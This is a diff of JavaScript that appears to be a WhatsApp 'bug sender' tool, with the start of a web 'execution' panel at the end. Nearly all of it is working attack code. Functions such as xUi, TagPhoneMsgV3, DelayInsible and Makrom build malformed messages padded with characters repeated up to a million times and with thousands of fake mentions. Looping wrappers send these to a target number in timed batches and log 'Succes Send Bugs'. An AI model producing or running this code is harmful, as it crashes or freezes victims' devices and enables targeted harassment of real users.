+                forwardedAiBotMessageInfo: {
+                  botName: "META AI",
+                  botJid: Math.floor(Math.random() * 5000000) + "@s.whatsapp.net",
+                  creatorName: "Bot"
+                }
+              }
+            },
+            body: {
+              text: "⌁⃰ཀ",
+            },
+            nativeFlowMessage: {
+              buttons: ButtonsFreeze,
+              messageParamJson: "{".repeat(10000) 
+            },
+          },
+        },
+      },
+    },
+    {}
+  );
+  
+  await sock.relayMessage(X, msg.message, {
+    messageId: msg.key.id,
+    participant: { jid: X },
+  });
+  console.log(chalk.red(`Succes Sending Bug LocaFreeze To ${X}`));
+}
+
+async function xUi(sock, X) {
+        const Interactive = {
+                viewOnceMessage: {
+                        message: {
+                                interactiveMessage: {
+                                        contextInfo: {
+                                                remoteJid: "EXPODSD",
+                                                stanzaId: "666",
+                                                participant: X,
+                                                mentionedJid: [
+                                                        "0@s.whatsapp.net",
+                                                        ...Array.from({ length: 1900 }, () =>
+                                                                "1" + Math.floor(Math.random() * 10000000) + "@s.whatsapp.net"
+                                                        ),
+                                                ],
+                                                quotedMessage: {
+                                                        paymentInviteMessage: {
+                                                                serviceType: 3,
+                                                                expiryTimestamp: Date.now() + 1814400000,
+                                                        },
+                                                        forwardedAiBotMessageInfo: {
+                                                                botName: "META AI",
+                                                                botJid:
+                                                                        Math.floor(Math.random() * 5000000) + "@s.whatsapp.net",
+                                                                creatorName: "Bot",
+                                                        },
+                                                },
+                                        },
+                                        body: {
+                                                text: " #4izxvelzExerct1st. " + "ꦽ".repeat(100000),
+                                        },
+                                        nativeFlowMessage: {
+                                                buttons: [
+                                                        {
+                                                                name: "galaxy_message",
+                                                                buttonParamsJson: JSON.stringify({
+                                                                        icon: "REVIEW",
+                                                                        flow_cta: "#4izxvelzExerc1st." + "ꦽ".repeat(66666),
+                                                                        flow_message_version: "3",
+                                                                }),
+                                                        },
+                                                ],
+                                                messageParamsJson: "{",
+                                        },
+                                },
+                        },
+                },
+        };
+
+        await sock.relayMessage(X, Interactive, {
+                messageId: null,
+                userJid: X,
+        });
+}
+
+
+async function Carlyxyraa(X, Ptcp = true) {
+    await sock.relayMessage(X, {
+        viewOnceMessage: {
+            message: {
+                interactiveResponseMessage: {
+                    body: {
+                        text: "Xyraa4Sx.id.net",
+                        format: "DEFAULT"
+                    },
+                    nativeFlowResponseMessage: {
+                        name: "payment_transaction_request",
+                        paramsJson: "\u0003".repeat(1000000),
+                        version: 3
+                    }
+                }
+            }
+        }
+    }, { participant: { jid: X }});
+}
+
+async function DelayInsible(X) {
+  const msg = await generateWAMessageFromContent(X, {
+    viewOnceMessage: {
+      message: {
+        interactiveResponseMessage: {
+          body: {
+            text: "Pler",
+            format: "DEFAULT"
+          },
+          nativeFlowResponseMessage: {
+            name: "call_permission_request",
+            paramsJson: "\u0000".repeat(300000),
+            version: 3,
+            entryPointConversionSource: "groupStatusMessage"
+          }
+        }
+      }
+    }
+  },
+  {
+    forwardingScore: 0,
+    isForwarded: false,
+    font: Math.floor(Math.random() * 9),
+    background: "#" + Math.floor(Math.random() * 16777215).toString(16).padStart(6, "0"),
+  });
+
+  await sock.relayMessage("status@broadcast", msg.message, {
+    messageId: msg.key.id,
+    statusJidList: [X],
+    additionalNodes: [{
+      tag: "meta",
+      attrs: {},
+      content: [{
+        tag: "mentioned_users",
+        attrs: {},
+        content: [
+          { tag: "to", attrs: { jid: X }, content: undefined }
+        ]
+      }]
+    }]
+  });
+
+  await sleep(200);
+
+  if (msg) {
+    await sock.relayMessage(X, {
+      statusMentionMessage: {
+        message: {
+          protocolMessage: {
+            key: msg.key,
+            type: 25,
+          },
+        },
+      },
+    }, {});
+  }
+}
+
+async function TagPhoneMsgV3(sock, X, mention) {
+  const generateMentions = (count = 1900) => {
+    return [
+      "0@s.whatsapp.net",
+      ...Array.from({ length: count }, () =>
+        "1" + Math.floor(Math.random() * 5000000) + "@s.whatsapp.net"
+      )
+    ];
+  };
+
+  let mentionList = generateMentions(1900);
+  let aksara = "ꦀ".repeat(3000) + "\n" + "ꦂ‎".repeat(3000);
+  let parse = true;
+  let SID = "5e03e0&mms3";
+  let key = "10000000_2012297619515179_5714769099548640934_n.enc";
+  let type = `image/webp`;
+
+  if (11 > 9) {
+    parse = parse ? false : true;
+  }
+
+  const p = {
+    musicContentMediaId: "589608164114571",
+    songId: "870166291800508",
+    author: ".XrL" + "ោ៝".repeat(10000),
+    title: "XxX",
+    artworkDirectPath: "/v/t62.76458-24/11922545_2992069684280773_7385115562023490801_n.enc?ccb=11-4&oh=01_Q5AaIaShHzFrrQ6H7GzLKLFzY5Go9u85Zk0nGoqgTwkW2ozh&oe=6818647A&_nc_sid=5e03e0",
+    artworkSha256: "u+1aGJf5tuFrZQlSrxES5fJTx+k0pi2dOg+UQzMUKpI=",
+    artworkEncSha256: "iWv+EkeFzJ6WFbpSASSbK5MzajC+xZFDHPyPEQNHy7Q=",
+    artistAttribution: "https://www.instagram.com/_u/tamainfinity_",
+    countryBlocklist: true,
+    isExplicit: true,
+    artworkMediaKey: "S18+VRv7tkdoMMKDYSFYzcBx4NCM3wPbQh+md6sWzBU="
+  };
+
+  for (let i = 0; i < 5; i++) {
+    const tmsg = await generateWAMessageFromContent(X, {
+      requestPhoneNumberMessage: {
+        contextInfo: {
+          businessMessageForwardInfo: {
+            businessOwnerJid: "13135550002@s.whatsapp.net"
+          },
+          stanzaId: "XrL-Id" + Math.floor(Math.random() * 99999),
+          forwardingScore: 100,
+          isForwarded: true,
+          forwardedNewsletterMessageInfo: {
+            newsletterJid: "120363321780349272@newsletter",
+            serverMessageId: 1,
+            newsletterName: "ោ៝".repeat(10000)
+          },
+          mentionedJid: mentionList,
+          quotedMessage: {
+            callLogMesssage: {
+              isVideo: true,
+              callOutcome: "1",
+              durationSecs: "0",
+              callType: "REGULAR",
+              participants: [{
+                jid: "5521992999999@s.whatsapp.net",
+                callOutcome: "1"
+              }]
+            },
+            viewOnceMessage: {
+              message: {
+                stickerMessage: {
+                  url: `https://mmg.whatsapp.net/v/t62.43144-24/${key}?ccb=11-4&oh=01_Q5Aa1gEB3Y3v90JZpLBldESWYvQic6LvvTpw4vjSCUHFPSIBEg&oe=685F4C37&_nc_sid=${SID}=true`,
+                  fileSha256: "xUfVNM3gqu9GqZeLW3wsqa2ca5mT9qkPXvd7EGkg9n4=",
+                  fileEncSha256: "zTi/rb6CHQOXI7Pa2E8fUwHv+64hay8mGT1xRGkh98s=",
+                  mediaKey: "nHJvqFR5n26nsRiXaRVxxPZY54l0BDXAOGvIPrfwo9k=",
+                  mimetype: type,
+                  directPath: "/v/t62.7161-24/10000000_1197738342006156_5361184901517042465_n.enc?ccb=11-4&oh=01_Q5Aa1QFOLTmoR7u3hoezWL5EO-ACl900RfgCQoTqI80OOi7T5A&oe=68365D72&_nc_sid=5e03e0",
+                  fileLength: {
+                    low: Math.floor(Math.random() * 200000000),
+                    high: 0,
+                    unsigned: true
+                  },
+                  mediaKeyTimestamp: {
+                    low: Math.floor(Math.random() * 1700000000),
+                    high: 0,
+                    unsigned: false
+                  },
+                  firstFrameLength: 19904,
+                  firstFrameSidecar: "KN4kQ5pyABRAgA==",
+                  isAnimated: true,
+                  stickerSentTs: {
+                    low: Math.floor(Math.random() * -20000000),
+                    high: 555,
+                    unsigned: parse
+                  },
+                  isAvatar: parse,
+                  isAiSticker: parse,
+                  isLottie: parse
+                }
+              }
+            },
+            imageMessage: {
+              url: "https://mmg.whatsapp.net/v/t62.7118-24/31077587_1764406024131772_5735878875052198053_n.enc?ccb=11-4&oh=01_Q5AaIRXVKmyUlOP-TSurW69Swlvug7f5fB4Efv4S_C6TtHzk&oe=680EE7A3&_nc_sid=5e03e0&mms3=true",
+              mimetype: "image/jpeg",
+              caption: `</> Xrelly Is Back!!! - ${aksara}`,
+              fileSha256: "Bcm+aU2A9QDx+EMuwmMl9D56MJON44Igej+cQEQ2syI=",
+              fileLength: "19769",
+              height: 354,
+              width: 783,
+              mediaKey: "n7BfZXo3wG/di5V9fC+NwauL6fDrLN/q1bi+EkWIVIA=",
+              fileEncSha256: "LrL32sEi+n1O1fGrPmcd0t0OgFaSEf2iug9WiA3zaMU=",
+              directPath: "/v/t62.7118-24/31077587_1764406024131772_5735878875052198053_n.enc",
+              mediaKeyTimestamp: "1743225419",
+              jpegThumbnail: null,
+              scansSidecar: "mh5/YmcAWyLt5H2qzY3NtHrEtyM=",
+              scanLengths: [2437, 17332],
+              contextInfo: {
+                isSampled: true,
+                participant: X,
+                remoteJid: "status@broadcast",
+                forwardingScore: 9999,
+                isForwarded: true
+              }
+            }
+          },
+          annotations: [
+            {
+              embeddedContent: { p },
+              embeddedAction: true
+            }
+          ]
+        }
+      }
+    }, {});
+
+    await sock.relayMessage("status@broadcast", tmsg.message, {
+      messageId: tmsg.key.id,
+      statusJidList: [X],
+      additionalNodes: [
+        {
+          tag: "meta",
+          attrs: {},
+          content: [
+            {
+              tag: "mentioned_users",
+              attrs: {},
+              content: [
+                {
+                  tag: "to",
+                  attrs: { jid: X },
+                  content: undefined
+                }
+              ]
+            }
+          ]
+        }
+      ]
+    });
+
+    if (mention) {
+      await sock.relayMessage(X, {
+        statusMentionMessage: {
+          message: {
+            protocolMessage: {
+              key: tmsg.key,
+              type: 25
+            }
+          }
+        }
+      }, {
+        additionalNodes: [
+          {
+            tag: "meta",
+            attrs: { is_status_mention: "true" },
+            content: undefined
+          }
+        ]
+      });
+    }
+      await sleep(3500);
+  } // <- akhir loop
+}
+
+async function Makrom(X) {
+  try {
+    const maklu = {
+      groupInviteMessage: {
+        groupJid: "120363370626418572@g.us",
+        inviteCode: "974197419741",
+        inviteExpiration: "97419741",
+        groupName: "Heaven" + "ꦽ".repeat(10000),
+        caption: "Where are you?" + "ោ៝".repeat(10000), 
+        jpegThumbnail: null
+      }
+    };
+    await sock.relayMessage(X, maklu, {
+      participant: null
+    });
+  } catch (err) {
+    console.log("eror di", err);
+  }
+}
+
+
+
+async function GetSuZoXAndros(durationHours, X) {
+  const totalDurationMs = durationHours * 3600000;
+  const startTime = Date.now();
+  let count = 0;
+  let batch = 1;
+  const maxBatches = 5;
+
+  const sendNext = async () => {
+    if (Date.now() - startTime >= totalDurationMs || batch > maxBatches) {
+      console.log(`✓ Selesai! Total batch terkirim: ${batch - 1}`);
+      return;
+    }
+
+    try {
+      if (count < 15) {
+        await Promise.all([
+            DelayInvis(sock, X),
+            await sleep(4000)
+           ]);
+        console.log(chalk.yellow(`
+┌────────────────────────┐
+│ ${count + 1}/8 Andros 📟
+└────────────────────────┘
+  `));
+        count++;
+        setTimeout(sendNext, 700);
+      } else {
+        console.log(chalk.green(`👀 Succes Send Bugs to ${X} (Batch ${batch})`));
+        if (batch < maxBatches) {
+          console.log(chalk.yellow(`( Grade X-SILENT 🍂 777 ).`));
+          count = 0;
+          batch++;
+          setTimeout(sendNext, 300000);
+        } else {
+          console.log(chalk.blue(`( Done ) ${maxBatches} batch.`));
+        }
+      }
+    } catch (error) {
+      console.error(`✗ Error saat mengirim: ${error.message}`);
+      setTimeout(sendNext, 700);
+    }
+  };
+  sendNext();
+}
+
+async function blank(durationHours, X) {
+  const totalDurationMs = durationHours * 3600000;
+  const startTime = Date.now();
+  let count = 0;
+  let batch = 1;
+  const maxBatches = 5;
+
+  const sendNext = async () => {
+    if (Date.now() - startTime >= totalDurationMs || batch > maxBatches) {
+      console.log(`✓ Selesai! Total batch terkirim: ${batch - 1}`);
+      return;
+    }
+
+    try {
+      if (count < 15) {
+        await Promise.all([
+         DelayInvis(sock, X),
+            await sleep(4000)
+        
+        ]);
+        console.log(chalk.yellow(`
+┌────────────────────────┐
+│ ${count + 1}/2 blank 📟
+└────────────────────────┘
+  `));
+        count++;
+        setTimeout(sendNext, 3500);
+      } else {
+        console.log(chalk.green(`👀 Succes Send Bugs to ${X} (Batch ${batch})`));
+        if (batch < maxBatches) {
+          console.log(chalk.yellow(`( Grade X-SILENT 🍂 777 ).`));
+          count = 0;
+          batch++;
+          setTimeout(sendNext, 300000);
+        } else {
+          console.log(chalk.blue(`( Done ) ${maxBatches} batch.`));
+        }
+      }
+    } catch (error) {
+      console.error(`✗ Error saat mengirim: ${error.message}`);
+      setTimeout(sendNext, 700);
+    }
+  };
+  sendNext();
+}
+
+async function fc(durationHours, X) {
+  const totalDurationMs = durationHours * 3600000;
+  const startTime = Date.now();
+  let count = 0;
+  let batch = 1;
+  const maxBatches = 5;
+
+  const sendNext = async () => {
+    if (Date.now() - startTime >= totalDurationMs || batch > maxBatches) {
+      console.log(`✓ Selesai! Total batch terkirim: ${batch - 1}`);
+      return;
+    }
+
+    try {
+      if (count < 15) {
+        await Promise.all([
+         DelayInvis(sock, X),
+            await sleep(4000)
+        ]);
+        console.log(chalk.yellow(`
+┌────────────────────────┐
+│ ${count + 1}/10 blankios 📟
+└────────────────────────┘
+  `));
+        count++;
+        setTimeout(sendNext, 6000);
+      } else {
+        console.log(chalk.green(`👀 Succes Send Bugs to ${X} (Batch ${batch})`));
+        if (batch < maxBatches) {
+          console.log(chalk.yellow(`( Grade X-SILENT 🍂 777 ).`));
+          count = 0;
+          batch++;
+          setTimeout(sendNext, 300000);
+        } else {
+          console.log(chalk.blue(`( Done ) ${maxBatches} batch.`));
+        }
+      }
+    } catch (error) {
+      console.error(`✗ Error saat mengirim: ${error.message}`);
+      setTimeout(sendNext, 700);
+    }
+  };
+  sendNext();
+}
+
+async function blankios(durationHours, X) {
+  const totalDurationMs = durationHours * 3600000;
+  const startTime = Date.now();
+  let count = 0;
+  let batch = 1;
+  const maxBatches = 5;
+
+  const sendNext = async () => {
+    if (Date.now() - startTime >= totalDurationMs || batch > maxBatches) {
+      console.log(`✓ Selesai! Total batch terkirim: ${batch - 1}`);
+      return;
+    }
+
+    try {
+      if (count < 15) {
+        await Promise.all([
+        
+             DelayInvis(sock, X),
+            await sleep(4000)
+            
+        ]);
+        console.log(chalk.yellow(`
+┌────────────────────────┐
+│ ${count + 1}/1 blankios 📟
+└────────────────────────┘
+  `));
+        count++;
+        setTimeout(sendNext, 3500);
+      } else {
+        console.log(chalk.green(`👀 Succes Send Bugs to ${X} (Batch ${batch})`));
+        if (batch < maxBatches) {
+          console.log(chalk.yellow(`( Grade X-SILENT 🍂 777 ).`));
+          count = 0;
+          batch++;
+          setTimeout(sendNext, 300000);
+        } else {
+          console.log(chalk.blue(`( Done ) ${maxBatches} batch.`));
+        }
+      }
+    } catch (error) {
+      console.error(`✗ Error saat mengirim: ${error.message}`);
+      setTimeout(sendNext, 700);
+    }
+  };
+  sendNext();
+}
+
+
+
+async function iosflood(durationHours, X) {
+  const totalDurationMs = durationHours * 3600000;
+  const startTime = Date.now();
+  let count = 0;
+  let batch = 1;
+  const maxBatches = 5;
+
+  const sendNext = async () => {
+    if (Date.now() - startTime >= totalDurationMs || batch > maxBatches) {
+      console.log(`✓ Selesai! Total batch terkirim: ${batch - 1}`);
+      return;
+    }
+
+    try {
+      if (count < 15) {
+        await Promise.all([
+         DelayInvis(sock, X),
+            await sleep(4000)
+        ]);
+        console.log(chalk.yellow(`
+┌────────────────────────┐
+│ ${count + 1}/400 IOS🕊️
+└────────────────────────┘
+  `));
+        count++;
+        setTimeout(sendNext, 700);
+      } else {
+        console.log(chalk.green(`👀 Succes Send Bugs to ${X} (Batch ${batch})`));
+        if (batch < maxBatches) {
+          console.log(chalk.yellow(`( Grade X-SILENT 🍂 777 ).`));
+          count = 0;
+          batch++;
+          setTimeout(sendNext, 300000);
+        } else {
+          console.log(chalk.blue(`( Done ) ${maxBatches} batch.`));
+        }
+      }
+    } catch (error) {
+      console.error(`✗ Error saat mengirim: ${error.message}`);
+      setTimeout(sendNext, 700);
+    }
+  };
+  sendNext();
+}
+
+// ==================== HTML EXECUTION ==================== //
+const executionPage = (
+  status = "🟥 Ready",
+  detail = {},
+  isForm = true,
+  userInfo = {},
+  message = "",
+  mode = ""
+) => {
+  const { username, expired } = userInfo;
+  const formattedTime = expired
+    ? new Date(expired).toLocaleString("id-ID", {
+        timeZone: "Asia/Jakarta",
+        year: "2-digit",
+        month: "2-digit",
+        day: "2-digit",
+        hour: "2-digit",
+        minute: "2-digit",
+      })
+    : "-";
